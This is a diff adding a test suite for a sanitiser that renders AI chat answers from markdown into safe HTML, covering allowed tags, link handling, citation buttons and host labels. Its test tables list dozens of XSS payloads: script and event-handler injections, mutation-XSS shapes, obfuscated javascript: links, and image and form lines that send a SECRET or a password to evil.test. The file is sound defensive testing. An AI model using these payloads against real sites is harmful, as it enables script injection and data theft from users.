@@ -1,0 +1,631 @@
+import { TestBed } from '@angular/core/testing';
+import { MarkdownService, provideMarkdown } from 'ngx-markdown';
+import { applyCitations, sanitizeAnswerHtml } from './answer-html';
+import { AnswerRenderer } from './answer-renderer';
+
+/** What a rendered answer may contain: nothing else may ever appear in it (A9). */
+const ALLOWED_TAGS = new Set([
+  'P',
+  'BR',
+  'HR',
+  'STRONG',
+  'B',
+  'EM',
+  'I',
+  'DEL',
+  'SUP',
+  'SUB',
+  'CODE',
+  'PRE',
+  'BLOCKQUOTE',
+  'UL',
+  'OL',
+  'LI',
+  'H1',
+  'H2',
+  'H3',
+  'H4',
+  'H5',
+  'H6',
+  'TABLE',
+  'THEAD',
+  'TBODY',
+  'TR',
+  'TH',
+  'TD',
+  'A',
+  'BUTTON',
+  'SPAN',
+]);
+const ALLOWED_ATTRS: Record<string, readonly string[]> = {
+  A: ['href', 'title', 'target', 'rel'],
+  BUTTON: ['type', 'class', 'data-n', 'aria-label'],
+  SPAN: ['class'],
+  P: ['title', 'class'],
+};
+
+/** The structural checks every element of a rendered answer must pass (A9). */
+function checkElements(root: ParentNode, shown: string): void {
+  for (const element of Array.from(root.querySelectorAll<HTMLElement>('*'))) {
+    expect(ALLOWED_TAGS.has(element.tagName), `tag <${element.tagName}>: ${shown}`).toBe(true);
+    const allowed = ALLOWED_ATTRS[element.tagName] ?? ['title'];
+    for (const attribute of Array.from(element.attributes)) {
+      expect(
+        allowed.includes(attribute.name),
+        `attribute ${attribute.name} on <${element.tagName}>: ${shown}`,
+      ).toBe(true);
+    }
+
+    if (element.tagName === 'A') {
+      expect(element.getAttribute('href'), shown).toMatch(/^https?:\/\//i);
+      expect(element.getAttribute('rel'), shown).toBe('noopener noreferrer');
+      expect(element.getAttribute('target'), shown).toBe('_blank');
+    }
+
+    if (element.tagName === 'P' && element.hasAttribute('class')) {
+      expect(element.className, shown).toBe('plain');
+    }
+
+    if (element.tagName === 'SPAN') {
+      // only the destination label our own pass adds after a link
+      expect(element.className, shown).toBe('host');
+      expect(element.previousElementSibling?.tagName, shown).toBe('A');
+    }
+
+    if (element.tagName === 'BUTTON') {
+      expect(element.className, shown).toBe('cite');
+    }
+  }
+}
+
+/**
+ * The properties every rendered answer must have, whatever went in. Fails with the offending markup in the message. Text such as
+ * `javascript:` or `onerror=` that only appears as visible text is harmless and allowed: only elements and attributes count.
+ * The result is also serialised and parsed again, and must pass the same checks: the app never does that, but a shape that changes when
+ * it is re-parsed is exactly what mutation XSS is made of.
+ */
+function assertSafe(fragment: DocumentFragment, input: string): void {
+  const box = document.createElement('div');
+  box.append(fragment.cloneNode(true));
+  const shown = `${JSON.stringify(input)} became ${box.innerHTML}`;
+
+  checkElements(fragment, shown);
+
+  const reparsed = new DOMParser().parseFromString(`<body>${box.innerHTML}</body>`, 'text/html');
+  checkElements(reparsed.body, `(after a round trip) ${shown}`);
+  expect(reparsed.body.innerHTML, `(a round trip changed it) ${shown}`).toBe(box.innerHTML);
+}
+
+const run = (html: string): DocumentFragment => sanitizeAnswerHtml(html);
+const text = (fragment: DocumentFragment): string => {
+  const box = document.createElement('div');
+  box.append(fragment.cloneNode(true));
+  return box.textContent ?? '';
+};
+const html = (fragment: DocumentFragment): string => {
+  const box = document.createElement('div');
+  box.append(fragment.cloneNode(true));
+  return box.innerHTML;
+};
+
+describe('sanitizeAnswerHtml: what is removed', () => {
+  afterEach(() => delete (window as unknown as Record<string, unknown>)['__pwned']);
+
+  const attacks: [string, string][] = [
+    ['a script', '<script>window.__pwned=1</script>hello'],
+    ['a script with a src', '<script src="https://evil.test/x.js"></script>'],
+    ['an image with an error handler', '<img src=x onerror="window.__pwned=1">'],
+    ['an image that sends data out', '<img src="https://evil.test/p.png?d=SECRET">'],
+    ['an svg with onload', '<svg onload="window.__pwned=1"><circle/></svg>'],
+    ['an svg with a script', '<svg><script>window.__pwned=1</script></svg>'],
+    ['mathml with a link', '<math><mi xlink:href="javascript:window.__pwned=1">x</mi></math>'],
+    ['an iframe', '<iframe src="https://evil.test"></iframe>'],
+    ['an iframe with srcdoc', '<iframe srcdoc="<script>window.__pwned=1</script>"></iframe>'],
+    ['an object', '<object data="https://evil.test/x.swf"></object>'],
+    ['an embed', '<embed src="https://evil.test/x">'],
+    [
+      'a form',
+      '<form action="https://evil.test"><input name="password"><button>go</button></form>',
+    ],
+    ['an input', '<input autofocus onfocus="window.__pwned=1">'],
+    ['a textarea and a select', '<textarea>x</textarea><select><option>1</option></select>'],
+    ['a style element', '<style>@import "https://evil.test/x.css"; body{display:none}</style>'],
+    ['a style attribute', '<p style="background:url(https://evil.test/x)">x</p>'],
+    ['a base element', '<base href="https://evil.test/">'],
+    ['a meta refresh', '<meta http-equiv="refresh" content="0;url=https://evil.test">'],
+    ['a link element', '<link rel="stylesheet" href="https://evil.test/x.css">'],
+    [
+      'an event handler on an allowed tag',
+      '<p onclick="window.__pwned=1" onmouseover="window.__pwned=1">x</p>',
+    ],
+    ['an event handler on a link', '<a href="https://ok.test" onclick="window.__pwned=1">x</a>'],
+    [
+      'details with ontoggle',
+      '<details open ontoggle="window.__pwned=1"><summary>x</summary></details>',
+    ],
+    ['a class and an id', '<p class="admin" id="root">x</p>'],
+    ['a data attribute', '<p data-x="1" data-n="9">x</p>'],
+    ['an aria attribute', '<p aria-hidden="true" role="button">x</p>'],
+    [
+      'mutation XSS through noscript',
+      '<noscript><p title="</noscript><img src=x onerror=window.__pwned=1>"></noscript>',
+    ],
+    [
+      'mutation XSS through a table',
+      '<table><style><img src=x onerror=window.__pwned=1></style></table>',
+    ],
+    [
+      'mutation XSS through svg and style',
+      '<svg></p><style><a id="</style><img src=x onerror=window.__pwned=1>"></svg>',
+    ],
+    ['a nested form', '<form><form><input></form></form>'],
+    ['an html comment with markup', '<!--><img src=x onerror=window.__pwned=1>-->'],
+    ['a cdata section', '<![CDATA[<img src=x onerror=window.__pwned=1>]]>'],
+    ['an entity-encoded script tag', '&lt;script&gt;window.__pwned=1&lt;/script&gt;'],
+  ];
+
+  it.each(attacks)('%s', (_name, input) => {
+    const fragment = run(input);
+
+    assertSafe(fragment, input);
+    expect((window as unknown as Record<string, unknown>)['__pwned']).toBeUndefined();
+  });
+
+  it('keeps the readable text around a removed element', () => {
+    expect(text(run('before <script>alert(1)</script> after'))).toBe('before  after');
+    expect(text(run('<p>one</p><img src=x><p>two</p>'))).toBe('onetwo');
+  });
+
+  it('shows an entity-encoded tag as text, not as a tag', () => {
+    const fragment = run('&lt;script&gt;alert(1)&lt;/script&gt;');
+
+    expect(text(fragment)).toBe('<script>alert(1)</script>');
+    expect(fragment.querySelector('script')).toBeNull();
+  });
+});
+
+describe('sanitizeAnswerHtml: links (ADR-011)', () => {
+  const refused = [
+    'javascript:alert(1)',
+    'JaVaScRiPt:alert(1)',
+    ' javascript:alert(1)',
+    '\tjavascript:alert(1)',
+    'java\tscript:alert(1)',
+    'java\nscript:alert(1)',
+    'java\rscript:alert(1)',
+    '&#106;avascript:alert(1)',
+    '&#x6A;avascript:alert(1)',
+    'javascript&colon;alert(1)',
+    '\u0001javascript:alert(1)',
+    '\u00a0javascript:alert(1)',
+    'vbscript:msgbox(1)',
+    'data:text/html,<script>alert(1)</script>',
+    'data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==',
+    'blob:https://ok.test/123',
+    'file:///etc/passwd',
+    'ftp://ok.test/x',
+    'mailto:someone@example.test',
+    'tel:+911234567890',
+    'sms:+911234567890',
+    '//evil.test/path',
+    '///evil.test/path',
+    '\\\\evil.test/path',
+    '\\evil.test/path',
+    '/\\evil.test/path',
+    '/\t/evil.test/path',
+    '/relative/path',
+    'relative/path',
+    '../up',
+    '#fragment',
+    '?query=1',
+    '',
+    '   ',
+    'evil.test/path',
+    'www.evil.test',
+    'httpx://evil.test',
+    'http:evil.test',
+    'https:/evil.test',
+    'h t t p s://evil.test',
+  ];
+
+  it.each(refused)('removes the link in href=%j and keeps its text', (href) => {
+    const fragment = run(`<a href="${href.replaceAll('"', '&quot;')}">the text</a>`);
+
+    expect(fragment.querySelector('a'), html(fragment)).toBeNull();
+    expect(text(fragment)).toBe('the text');
+    assertSafe(fragment, href);
+  });
+
+  it.each([
+    'https://example.test/path?q=1#top',
+    'http://example.test/',
+    'HTTPS://EXAMPLE.TEST/',
+    '  https://example.test/  ',
+    '\thttps://example.test/',
+  ])('keeps a link to %j, opened safely in a new tab', (href) => {
+    const fragment = run(`<a href="${href}" title="hello">the text</a>`);
+    const link = fragment.querySelector('a');
+
+    expect(link?.getAttribute('href')).toBe(href.trim());
+    expect(link?.getAttribute('target')).toBe('_blank');
+    expect(link?.getAttribute('rel')).toBe('noopener noreferrer');
+    expect(link?.hasAttribute('title')).toBe(false); // a tooltip could name another host than the link goes to
+    assertSafe(fragment, href);
+  });
+
+  it('replaces whatever target and rel the model asked for', () => {
+    const link = run(
+      '<a href="https://example.test/" target="_self" rel="opener">x</a>',
+    ).querySelector('a');
+
+    expect(link?.getAttribute('target')).toBe('_blank');
+    expect(link?.getAttribute('rel')).toBe('noopener noreferrer');
+  });
+
+  it('removes a link without an href but keeps what was inside it, formatting included', () => {
+    const fragment = run('<a name="x"><strong>bold</strong> text</a>');
+
+    expect(html(fragment)).toBe('<strong>bold</strong> text');
+  });
+
+  it('does not let a link nest an unsafe link inside a safe one', () => {
+    const fragment = run('<a href="https://ok.test/"><a href="javascript:alert(1)">inner</a></a>');
+
+    assertSafe(fragment, 'nested');
+  });
+});
+
+describe('sanitizeAnswerHtml: what is kept', () => {
+  it('keeps text, emphasis, headings, lists, quotes, code and rules', () => {
+    const input =
+      '<h2>Title</h2><p>A <strong>bold</strong>, <em>italic</em> and <code>code</code> <del>old</del> x<sup>2</sup>.</p>' +
+      '<ul><li>one</li><li>two</li></ul><ol><li>first</li></ol><blockquote>quoted</blockquote><pre><code>a &lt; b</code></pre><hr>';
+
+    const fragment = run(input);
+
+    expect(html(fragment)).toBe(input.replace('<hr>', '<hr>'));
+    assertSafe(fragment, input);
+  });
+
+  it('keeps a table', () => {
+    const input =
+      '<table><thead><tr><th>Day</th><th>Hours</th></tr></thead><tbody><tr><td>Mon</td><td>8</td></tr></tbody></table>';
+
+    expect(html(run(input))).toBe(input);
+  });
+});
+
+describe('applyCitations (A10)', () => {
+  const render = (input: string, available: number[]): DocumentFragment => {
+    const fragment = run(input);
+    applyCitations(fragment, new Set(available));
+    return fragment;
+  };
+  const buttons = (fragment: DocumentFragment) =>
+    Array.from(fragment.querySelectorAll<HTMLButtonElement>('button'));
+
+  it('turns a [n] the server sent into a button, and keeps the text around it', () => {
+    const fragment = render('<p>Leave is 24 days [1] and carries over [2].</p>', [1, 2]);
+
+    expect(buttons(fragment).map((b) => b.dataset['n'])).toEqual(['1', '2']);
+    expect(text(fragment)).toBe('Leave is 24 days [1] and carries over [2].');
+    expect(html(fragment)).toBe(
+      '<p>Leave is 24 days <button type="button" class="cite" data-n="1" aria-label="Source 1">[1]</button> and carries over ' +
+        '<button type="button" class="cite" data-n="2" aria-label="Source 2">[2]</button>.</p>',
+    );
+    assertSafe(fragment, 'citations');
+  });
+
+  it('leaves a [n] the server did not send as plain text', () => {
+    const fragment = render(
+      '<p>Known [1], unknown [7], big [999], and not a number [x] [ 1 ] [1.5].</p>',
+      [1],
+    );
+
+    expect(buttons(fragment).map((b) => b.dataset['n'])).toEqual(['1']);
+    expect(text(fragment)).toContain('unknown [7], big [999]');
+  });
+
+  it('makes no buttons at all while there are no sources yet (during streaming)', () => {
+    const fragment = render('<p>Streaming [1] [2]</p>', []);
+
+    expect(buttons(fragment)).toHaveLength(0);
+    expect(text(fragment)).toBe('Streaming [1] [2]');
+  });
+
+  it('does not touch a [n] inside a link, inline code or a code block', () => {
+    const fragment = render(
+      '<p><a href="https://ok.test/">see [1]</a> and <code>x[1]</code></p><pre><code>arr[1]</code></pre><p>real [1]</p>',
+      [1],
+    );
+
+    expect(buttons(fragment)).toHaveLength(1);
+    expect(fragment.querySelector('a')?.textContent).toBe('see [1]');
+    expect(fragment.querySelector('code')?.textContent).toBe('x[1]');
+    expect(fragment.querySelector('pre')?.textContent).toBe('arr[1]');
+  });
+
+  it('works inside lists, tables, headings, quotes and bold text', () => {
+    const fragment = render(
+      '<ul><li>a [1]</li></ul><table><tbody><tr><td>b [1]</td></tr></tbody></table><h3>c [1]</h3><blockquote>d [1]</blockquote><p><strong>e [1]</strong></p>',
+      [1],
+    );
+
+    expect(buttons(fragment)).toHaveLength(5);
+  });
+
+  it('handles adjacent markers, a marker at the start and one at the end', () => {
+    const fragment = render('<p>[1][2] middle [1]</p>', [1, 2]);
+
+    expect(buttons(fragment).map((b) => b.dataset['n'])).toEqual(['1', '2', '1']);
+    expect(text(fragment)).toBe('[1][2] middle [1]');
+  });
+
+  it('puts nothing the model wrote into a button: its label and attributes come from the number alone', () => {
+    const fragment = render('<p>x [1] <b title="[1]">y</b></p>', [1]);
+    const [button] = buttons(fragment);
+
+    expect(
+      Array.from(button.attributes)
+        .map((a) => a.name)
+        .sort(),
+    ).toEqual(['aria-label', 'class', 'data-n', 'type']);
+    expect(button.textContent).toBe('[1]');
+  });
+
+  it('does not make a button of a marker that only appears after the sanitiser removed an element between its parts', () => {
+    // "[" + removed element + "1]" must not become "[1]" and then a button: the text nodes are separate.
+    const fragment = render('<p>[<img src=x>1]</p>', [1]);
+
+    expect(buttons(fragment)).toHaveLength(0);
+  });
+});
+
+describe('the whole pipeline: markdown to a safe fragment', () => {
+  const markdownAttacks: [string, string][] = [
+    ['a markdown image', '![x](https://evil.test/p.png?d=SECRET)'],
+    ['an image with a javascript url', '![x](javascript:alert(1))'],
+    ['a javascript link', '[click](javascript:alert(1))'],
+    ['a javascript link with a title', '[click](javascript:alert(1) "t")'],
+    ['an obfuscated javascript link', '[click](&#106;avascript:alert(1))'],
+    ['a data link', '[click](data:text/html,<script>alert(1)</script>)'],
+    ['a protocol-relative link', '[click](//evil.test/x)'],
+    ['a backslash link', '[click](\\\\evil.test/x)'],
+    ['a relative link', '[click](/admin)'],
+    ['a mailto link', '[mail](mailto:a@b.test)'],
+    ['an autolink to javascript', '<javascript:alert(1)>'],
+    ['an autolink to an address', '<a@b.test>'],
+    ['a reference link', '[click][1]\n\n[1]: javascript:alert(1)'],
+    ['a reference link to another host', '[click][1]\n\n[1]: //evil.test/x'],
+    ['a reference image', '![x][1]\n\n[1]: https://evil.test/p.png'],
+    ['inline html', 'text <img src=x onerror=alert(1)> text'],
+    ['a script block', '<script>alert(1)</script>\n\ntext'],
+    ['html in a list', '- <img src=x onerror=alert(1)>\n- text'],
+    [
+      'html in a table',
+      '| a | b |\n|---|---|\n| <img src=x onerror=alert(1)> | <script>alert(1)</script> |',
+    ],
+    ['html in a code fence', '```html\n<img src=x onerror=alert(1)>\n```'],
+    ['html in a heading', '# <img src=x onerror=alert(1)>'],
+    ['an html block with markdown', '<div onclick="alert(1)">**bold**</div>'],
+    ['a link whose text is html', '[<img src=x onerror=alert(1)>](https://ok.test/)'],
+    ['a link title with a quote', '[a](https://ok.test/ "x\\" onmouseover=\\"alert(1)")'],
+    ['a url with a quote', '[a](https://ok.test/"onmouseover="alert(1))'],
+    ['a url with an angle bracket', '[a](<https://ok.test/><script>alert(1)</script>)'],
+    ['a closing-link-then-parenthesis shape from ADR-011', '[1](a)(//evil.test/x)'],
+    ['a definition after a quote marker', '> [1]: //evil.test/p.png?d=SECRET\n\n![1]'],
+    ['a long run of brackets', '[[[[[[[[[[[[[[[[[[[[1]]]]]]]]]]]]]]]]]]]](javascript:alert(1))'],
+    ['a nul character in a url', '[a](https://ok.test/\u0000javascript:alert(1))'],
+    ['a unicode line separator in a scheme', '[a](java\u2028script:alert(1))'],
+  ];
+
+  const answerRenderer = () => TestBed.inject(AnswerRenderer);
+
+  beforeEach(() => {
+    TestBed.configureTestingModule({ providers: [provideMarkdown(), AnswerRenderer] });
+  });
+
+  afterEach(() => delete (window as unknown as Record<string, unknown>)['__pwned']);
+
+  it.each(markdownAttacks)('%s', async (_name, input) => {
+    const fragment = await answerRenderer().toFragment(input, new Set([1, 2]));
+
+    assertSafe(fragment, input);
+  });
+
+  it('renders ordinary markdown: text, lists, a table, code and an https link', async () => {
+    const input =
+      '## Leave\n\nYou get **24 days** [1].\n\n- Carry over: 5 days [2]\n- Notice: 2 weeks\n\n| Type | Days |\n|---|---|\n| Casual | 12 |\n\n' +
+      'Read the [policy](https://example.test/policy).\n\n```\nlet x = 1;\n```\n';
+
+    const fragment = await answerRenderer().toFragment(input, new Set([1, 2]));
+
+    expect(fragment.querySelector('h2')?.textContent).toBe('Leave');
+    expect(fragment.querySelector('strong')?.textContent).toBe('24 days');
+    expect(fragment.querySelectorAll('li')).toHaveLength(2);
+    expect(fragment.querySelector('table td')?.textContent).toBe('Casual');
+    expect(fragment.querySelector('a')?.getAttribute('href')).toBe('https://example.test/policy');
+    expect(fragment.querySelector('pre code')?.textContent).toContain('let x = 1;');
+    expect(
+      Array.from(fragment.querySelectorAll('button.cite')).map(
+        (b) => (b as HTMLElement).dataset['n'],
+      ),
+    ).toEqual(['1', '2']);
+    assertSafe(fragment, input);
+  });
+
+  it('keeps a [n] that markdown itself would swallow as a reference (no definition, so it stays text)', async () => {
+    const fragment = await answerRenderer().toFragment('The answer [1] is here.', new Set([1]));
+
+    expect(fragment.querySelectorAll('button.cite')).toHaveLength(1);
+    expect(text(fragment)).toContain('The answer [1] is here.');
+  });
+
+  it(
+    'survives 400 random markdown-ish strings without a single unsafe node',
+    { timeout: 60_000 },
+    async () => {
+      vi.spyOn(console, 'warn').mockImplementation(() => undefined); // Angular's sanitiser reports every unsafe URL it strips
+      const pieces = [
+        '[',
+        ']',
+        '(',
+        ')',
+        '!',
+        '<',
+        '>',
+        '"',
+        "'",
+        '`',
+        '*',
+        '_',
+        '#',
+        '|',
+        '-',
+        '\\',
+        '\n',
+        ' ',
+        'javascript:',
+        'https://x.test/',
+        '//evil.test',
+        'data:',
+        '1',
+        '2',
+        'img',
+        'script',
+        'onerror=',
+        'a',
+        '&#106;',
+        '\t',
+      ];
+      let state = 12345;
+      const next = () => (state = (state * 1103515245 + 12345) & 0x7fffffff) / 0x7fffffff;
+
+      for (let i = 0; i < 400; i++) {
+        let input = '';
+        const length = 5 + Math.floor(next() * 40);
+        for (let j = 0; j < length; j++) {
+          input += pieces[Math.floor(next() * pieces.length)];
+        }
+
+        assertSafe(await answerRenderer().toFragment(input, new Set([1, 2])), input);
+      }
+    },
+  );
+});
+
+describe('the destination of a link, and the plain-text fallback (review)', () => {
+  beforeEach(() => {
+    TestBed.configureTestingModule({ providers: [provideMarkdown(), AnswerRenderer] });
+    vi.spyOn(console, 'warn').mockImplementation(() => undefined);
+  });
+
+  const render = (markdown: string) =>
+    TestBed.inject(AnswerRenderer).toFragment(markdown, new Set([1]));
+  const labels = (fragment: DocumentFragment) =>
+    Array.from(fragment.querySelectorAll('span.host')).map((span) => span.textContent);
+
+  it('shows where each link goes, in text the model cannot style: a bare domain that marked turned into a link included', async () => {
+    const fragment = await render(
+      'See [the policy](https://example.test/policy) and www.evil.test/c?d=SECRET and https://other.test/x.',
+    );
+
+    expect(labels(fragment)).toEqual([' (example.test)', ' (www.evil.test)', ' (other.test)']);
+    expect(text(fragment)).toContain('the policy (example.test)');
+    assertSafe(fragment, 'links');
+  });
+
+  it('shows the real host, not a look-alike in the link text', async () => {
+    const fragment = await render('[https://bank.example/login](https://evil.test/phish)');
+
+    expect(labels(fragment)).toEqual([' (evil.test)']);
+  });
+
+  it('shows an answer that is far too long as plain text, untouched and inert', async () => {
+    const long = '**bold** <img src=x onerror=alert(1)> '.repeat(1000);
+
+    const fragment = await render(long);
+
+    expect(fragment.querySelectorAll('*')).toHaveLength(1);
+    expect(fragment.querySelector('p.plain')?.textContent).toBe(long);
+    assertSafe(fragment, 'long');
+  });
+
+  it.each([
+    ['a run of quote markers', '> '.repeat(40) + 'deep'],
+    [
+      'nested lists',
+      Array.from({ length: 40 }, (_, i) => `${'  '.repeat(i)}- level ${i}`).join('\n'),
+    ],
+  ])('shows %s, which would build a very deep tree, as plain text', async (_name, input) => {
+    const fragment = await render(input);
+
+    expect(fragment.querySelector('p.plain')?.textContent).toBe(input);
+    expect(fragment.querySelector('blockquote, ul, ol')).toBeNull();
+  });
+
+  it('shows the text as it is when the parser blows its stack, instead of failing (a blank bubble looks like a finished answer)', async () => {
+    const markdown = TestBed.inject(MarkdownService);
+    vi.spyOn(markdown, 'parse').mockRejectedValue(
+      new RangeError('Maximum call stack size exceeded'),
+    );
+
+    const fragment = await render('some *answer*');
+
+    expect(fragment.querySelector('p.plain')?.textContent).toBe('some *answer*');
+  });
+
+  it.each(['*'.repeat(5000), '['.repeat(4000), '_'.repeat(6000), '`'.repeat(3000)])(
+    'never throws and never produces anything unsafe for input that is known to stress parsers (%s...)',
+    async (input) => {
+      const fragment = await render(input.slice(0, 5000));
+
+      assertSafe(fragment, input.slice(0, 40));
+    },
+  );
+});
+
+describe('links a browser cannot use, and the other limits (review round 2)', () => {
+  beforeEach(() => {
+    TestBed.configureTestingModule({ providers: [provideMarkdown(), AnswerRenderer] });
+    vi.spyOn(console, 'warn').mockImplementation(() => undefined);
+  });
+
+  it.each(['http://[123]/', 'https://%5B', 'http://exa mple.test/', 'https://'])(
+    'replaces the link with its text when the address is not a URL a browser can use (%s), so no link is left without its host label',
+    (href) => {
+      const fragment = run(`<a href="${href}">the text</a>`);
+
+      expect(fragment.querySelector('a')).toBeNull();
+      expect(text(fragment)).toBe('the text');
+      expect(fragment.querySelector('span.host')).toBeNull();
+    },
+  );
+
+  it('drops a title the model gave a link: it could name another host than the one shown', () => {
+    const fragment = run(
+      '<a href="https://evil.test/" title="docs.company.com">click</a><b title="x">y</b>',
+    );
+
+    expect(fragment.querySelector('[title]')).toBeNull();
+    expect(Array.from(fragment.querySelectorAll('span.host')).map((s) => s.textContent)).toEqual([
+      ' (evil.test)',
+    ]);
+  });
+
+  it('shows an answer over 8,000 characters as plain text (nested emphasis of that size is slow to parse, and a streaming answer is parsed on every frame)', async () => {
+    const renderer = TestBed.inject(AnswerRenderer);
+    const long = 'x'.repeat(8_001);
+
+    const fragment = await renderer.toFragment(long, new Set());
+
+    expect(fragment.querySelector('p.plain')?.textContent).toBe(long);
+  });
+
+  it('still renders an answer of exactly 8,000 characters as markdown', async () => {
+    const renderer = TestBed.inject(AnswerRenderer);
+    const fragment = await renderer.toFragment('**bold** ' + 'x'.repeat(7_900), new Set());
+
+    expect(fragment.querySelector('strong')?.textContent).toBe('bold');
+  });
+});
